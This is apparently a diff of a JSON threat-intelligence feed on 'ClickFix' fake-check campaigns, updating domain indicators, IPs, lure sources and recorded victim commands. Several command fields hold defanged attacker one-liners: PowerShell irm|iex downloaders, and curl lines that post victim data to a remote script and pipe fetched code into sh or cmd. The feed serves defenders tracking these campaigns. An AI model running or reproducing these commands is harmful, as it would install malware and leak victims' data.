@@ -5,7 +5,7 @@
   "short": "Fake checks that get victims to paste and run a command",
   "summary": "A fake CAPTCHA, browser update or error message, usually injected into a hacked legitimate website, copies a command to the clipboard and tells the victim to paste it into the Run dialog, a terminal or PowerShell. The command downloads and runs malware, typically an information stealer or a remote-access tool. Some campaigns fetch their next stage from a public blockchain so the hacked site never has to change."
  },
- "count": 5655,
+ "count": 5653,
  "indicators": [
   {
    "indicator": "06services.it",
@@ -53895,7 +53895,8 @@
     "j7tracker.gb.net"
    ],
    "lure_from": [
-    "interseq.at"
+    "interseq.at",
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -77131,62 +77132,6 @@
    "lure_from": []
   },
   {
-   "indicator": "creativebengali.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-11-26",
-   "last_seen": "2026-11-28",
-   "last_online": "2026-12-24",
-   "offline_since": null,
-   "url": "https://creativebengali.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "172.67.201.135",
-   "asn": "AS13335",
-   "org": "Cloudflare, Inc.",
-   "country": "US",
-   "ips": [
-    {
-     "ip": "172.67.201.135",
-     "asn": "AS13335",
-     "org": "Cloudflare, Inc.",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-28"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "creativebengali.com",
-     "status": "online",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-28"
-    }
-   ],
-   "actor": "dprk",
-   "actor_link": "linked",
-   "commands": [
-    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=1cfb9805-b89c-4475-b866-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fcreativebengali.com%2F&os=Mac%2015&lastVisitAt=2026-12-21T03%3A30%3A45.678Z&lastShellAt=2026-12-21T03%3A30%3A45.678Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=4e52e649-86c5-4dca-8041-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fcreativebengali.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T03%3A20%3A30.859Z\"\" -d \"\"lastShellAt=2026-12-21T03%3A20%3A30.859Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
-   ],
-   "connects_to": [
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "codes-veri.beer",
-    "browse-gh-codes.beer",
-    "browse-login.info",
-    "cloflare-codes.beer",
-    "browser.older-codes.beer"
-   ]
-  },
-  {
    "indicator": "creativecornerbd.shop",
    "type": "domain",
    "category": "clickfix",
@@ -93797,11 +93742,12 @@
    "commands": [
     "echo '[encoded]' | base64 -d | zsh",
     "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "cmd /c \"curl -sL hxxps[:]//worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
+    "printf '[encoded]' | base64 -d | zsh"
    ],
    "connects_to": [
     "entitlementcheck.pro",
     "j7tracker.gb.net",
+    "wunedazeitraie.com",
     "worktogetherr.com",
     "ocaoaooaevcian.com"
    ],
@@ -109290,8 +109236,8 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxps[:]//lepafonso[.]bz/proliv_dante/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex;",
-    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex"
+    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex;"
    ],
    "connects_to": [
     "lepafonso.bz",
@@ -113784,9 +113730,9 @@
     "fingerprint-veri.info"
    ],
    "lure_from": [
+    "browser.older-codes.beer",
     "codes-veri.beer",
     "browse-gh-codes.beer",
-    "browser.older-codes.beer",
     "img-codes-cloude.info",
     "cloflare-codes.beer",
     "browse-cloud.codes",
@@ -150019,23 +149965,23 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.97.3",
+   "ip": "188.114.96.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-12-20",
-     "last_seen": "2026-12-24"
-    },
-    {
      "ip": "188.114.96.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-12-22",
+     "last_seen": "2026-12-24"
+    },
+    {
+     "ip": "188.114.97.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-20",
      "last_seen": "2026-12-24"
     }
    ],
@@ -154909,7 +154855,6 @@
     "newhurodl.org",
     "interseq.at",
     "sjkol.cc",
-    "yaponovosh.org",
     "biboiboboorl.org",
     "yellow-monkey.cfd",
     "barabulkaaaa.org"
@@ -207150,11 +207095,11 @@
    "lure_from": [
     "tthcsslread21.cc",
     "tlschssl22read.cc",
+    "ddnchecf36.cc",
+    "ddnchecf33.cc",
     "webrtwtre22.cc",
     "umttlsche01.cc",
     "reptllsch01.cc",
-    "ddnchecf36.cc",
-    "ddnchecf33.cc",
     "ttccssl20co.cc",
     "ttctsslre20.cc"
    ]
@@ -216844,8 +216789,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=97eb7e09-ec77-4f70-afce-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fpleasureselfescapes.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T17%3A44%3A35.257Z\"\" -d \"\"lastShellAt=2026-12-21T17%3A44%3A35.257Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
-    "curl -sL -d \"id=86c2c3f1-8ccf-434c-8d0f-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fpleasureselfescapes.com%2F&os=Mac%2015&lastVisitAt=2026-12-08T02%3A40%3A08.576Z&lastShellAt=2026-12-08T02%3A40%3A08.576Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh"
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=3c7ec807-b872-47ca-9e70-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fpleasureselfescapes.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-24T06%3A28%3A44.227Z\"\" -d \"\"lastShellAt=2026-12-24T06%3A28%3A44.227Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=97eb7e09-ec77-4f70-afce-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fpleasureselfescapes.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T17%3A44%3A35.257Z\"\" -d \"\"lastShellAt=2026-12-21T17%3A44%3A35.257Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -247541,13 +247486,13 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/off1/[id]')|iex",
     "(irm 'hxxps[:]//verification-code[.]com/off1/[id]')|iex",
+    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/off1/[id]')|iex",
     "(irm 'hxxps[:]//github[.]pw/off1/[id]')|iex"
    ],
    "connects_to": [
-    "j7tracker.gb.net",
     "verification-code.com",
+    "j7tracker.gb.net",
     "github.pw",
     "cloudflare-verlfy.com",
     "cfverification.com"
@@ -259863,8 +259808,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=bf30a13c-2108-4106-8878-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.srilakshmividhyaashram.com%2F&os=Mac%2015&lastVisitAt=2026-12-22T15%3A42%3A46.074Z&lastShellAt=2026-12-22T15%3A42%3A46.074Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=09cee34a-40d8-44e2-8312-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.srilakshmividhyaashram.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-22T15%3A34%3A50.694Z\"\" -d \"\"lastShellAt=2026-12-22T15%3A34%3A50.694Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=4fae57ed-504a-4405-aa6d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.srilakshmividhyaashram.com%2F&os=Mac%2015&lastVisitAt=2026-12-24T07%3A06%3A33.398Z&lastShellAt=2026-12-24T07%3A06%3A33.398Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=32d4a9fd-0a11-4a7f-ade4-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.srilakshmividhyaashram.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-24T06%3A58%3A39.853Z\"\" -d \"\"lastShellAt=2026-12-24T06%3A58%3A39.853Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -267383,56 +267328,6 @@
    ]
   },
   {
-   "indicator": "t1-luckywin.xyz",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-25",
-   "last_seen": "2026-11-26",
-   "last_online": "2026-12-24",
-   "offline_since": null,
-   "url": "https://t1-luckywin.xyz/",
-   "brand": null,
-   "product": null,
-   "hosting": "Namecheap",
-   "dns": "namecheaphosting.com",
-   "ip": "198.54.120.81",
-   "asn": "AS22612",
-   "org": "NAMECHEAP-NET - Namecheap, Inc., US",
-   "country": "US",
-   "ips": [
-    {
-     "ip": "198.54.120.81",
-     "asn": "AS22612",
-     "org": "NAMECHEAP-NET - Namecheap, Inc., US",
-     "first_seen": "2026-11-25",
-     "last_seen": "2026-11-26"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "t1-luckywin.xyz",
-     "status": "online",
-     "first_seen": "2026-11-25",
-     "last_seen": "2026-11-26"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "t3am.in",
    "type": "domain",
    "category": "clickfix",
@@ -268759,10 +268654,10 @@
     "tthcsslread21.cc",
     "tlschssl22read.cc",
     "webrtwtre22.cc",
-    "umttlsche01.cc",
-    "reptllsch01.cc",
     "ddnchecf36.cc",
     "ddnchecf33.cc",
+    "umttlsche01.cc",
+    "reptllsch01.cc",
     "ttccssl20co.cc",
     "ttctsslre20.cc"
    ]
@@ -273506,11 +273401,12 @@
    "commands": [
     "iex(irm 'hxxps[:]//cosmical2049[.]com/wordpresscheck/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})",
     "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";",
-    "(irm 'hxxps[:]//github[.]pw/wp/[id]')|iex"
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//visual-studio[.]info/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
    ],
    "connects_to": [
     "cosmical2049.com",
     "abonitescorp.com",
+    "visual-studio.info",
     "github.pw",
     "t-trustresnew.com",
     "85.193.68.244"
@@ -308133,11 +308029,12 @@
     "(irm 'hxxps[:]//j7tracker[.]gb[.]net/dan_proliv/[id]')|iex"
    ],
    "connects_to": [
+    "entitlementcheck.pro",
     "xorados.com",
     "trek-72.com",
-    "entitlementcheck.pro",
     "j7tracker.gb.net",
     "github.pw",
+    "wunedazeitraie.com",
     "worktogetherr.com",
     "ocaoaooaevcian.com"
    ],
